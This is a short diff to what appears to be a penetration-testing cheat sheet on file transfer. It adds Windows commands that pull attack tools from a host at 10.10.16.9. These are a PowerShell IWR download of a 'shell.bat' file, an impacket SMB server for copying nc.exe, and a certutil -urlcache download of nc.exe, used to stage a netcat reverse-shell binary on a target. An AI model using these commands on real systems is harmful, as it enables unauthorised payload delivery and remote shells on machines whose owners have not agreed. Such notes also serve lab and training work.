@@ -20,3 +20,18 @@ function __curl() {
 
 __curl http://www.google.com/favicon.ico > mine.ico
 ```
+
+# Windows
+### Also Check the powershell tab
+```
+powershell IWR http://10.10.16.9/shell.bat -OutFile shell.bat
+```
+### SMB
+```
+python3 /usr/share/doc/python3-impacket/examples/smbserver.py kali .
+copy \\10.10.16.9\kali\nc.exe nc.exe
+```
+### certutil 
+```
+certutil -urlcache -f http://10.10.16.9/nc.exe nc.exe
+```
